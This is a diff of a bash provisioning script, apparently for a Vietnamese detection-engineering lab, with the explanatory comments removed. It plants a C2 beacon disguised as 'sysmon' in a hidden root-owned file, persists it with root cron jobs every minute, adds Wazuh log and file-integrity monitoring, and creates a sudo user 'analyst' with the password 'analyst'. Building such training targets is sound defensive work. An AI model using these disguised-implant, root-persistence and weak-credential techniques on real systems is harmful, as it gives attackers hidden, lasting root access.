@@ -1,10 +1,7 @@
 #!/bin/bash
-# Chay LAN DAU tren target, quyen 'ubuntu'. $1 = mat khau sudo.
-# Gieo implant C2 nguy trang + log giam sat ket noi (/var/log/netmon.log) cho detection engineering.
 PW="$1"
 S(){ echo "$PW" | sudo -S "$@"; }
 
-# ===== 1) Implant beacon (nguy trang 'sysmon') - cron moi phut =====
 cat > /tmp/.sysmon <<'SH'
 #!/bin/bash
 # "sysmon" - thuc chat la beacon C2 nguy trang (persistence). Cron chay moi phut.
@@ -21,7 +18,6 @@ S cp /tmp/.sysmon /usr/local/bin/.sysmon
 S chmod 755 /usr/local/bin/.sysmon
 S chown root:root /usr/local/bin/.sysmon
 
-# ===== 2) Monitor ket noi (sinh dong lanh tinh lam nhieu + xac nhan .5 khi con ket noi) =====
 cat > /tmp/netmon <<'SH'
 #!/bin/bash
 exec 2>/dev/null
@@ -35,22 +31,16 @@ S cp /tmp/netmon /usr/local/bin/netmon
 S chmod 755 /usr/local/bin/netmon
 S bash -c ': > /var/log/netmon.log; chmod 644 /var/log/netmon.log'
 
-# ===== 3) Persistence: cron moi phut (quyen root) =====
 S bash -c 'printf "%s\n%s\n" "* * * * * root /usr/local/bin/.sysmon" "* * * * * root /usr/local/bin/netmon" > /etc/cron.d/sysmon; chmod 644 /etc/cron.d/sysmon'
 S service cron restart 2>/dev/null || S systemctl restart cron 2>/dev/null || true
 S service rsyslog start 2>/dev/null || S systemctl start rsyslog 2>/dev/null || true
 
-# (Khong can ground-truth root: cong C2 ca nhan hoa duoc prestop doc lai tu chinh dong beacon
-#  trong /var/log/netmon.log luc cham diem.)
-
-# ===== 4) Wazuh agent: giam sat netmon.log (cho SV viet luat) + FIM (cho san qua dashboard) =====
 LF='<localfile><log_format>syslog</log_format><location>/var/log/netmon.log</location></localfile>'
 FIM='<directories realtime="yes" check_all="yes" report_changes="yes">/usr/local/bin,/etc/cron.d,/tmp</directories>'
 S sed -i "s#</ossec_config>#${LF}</ossec_config>#" /var/ossec/etc/ossec.conf 2>/dev/null
 S sed -i "s#<syscheck>#<syscheck>\n    ${FIM}#" /var/ossec/etc/ossec.conf 2>/dev/null
 S systemctl restart wazuh-agent 2>/dev/null || S service wazuh-agent restart 2>/dev/null || true
 
-# ===== 6) analyst cho DEFENDER SSH sang dieu tra =====
 S useradd -m -s /bin/bash analyst 2>/dev/null
 S bash -c 'echo "analyst:analyst" | chpasswd'
 S usermod -aG sudo analyst 2>/dev/null
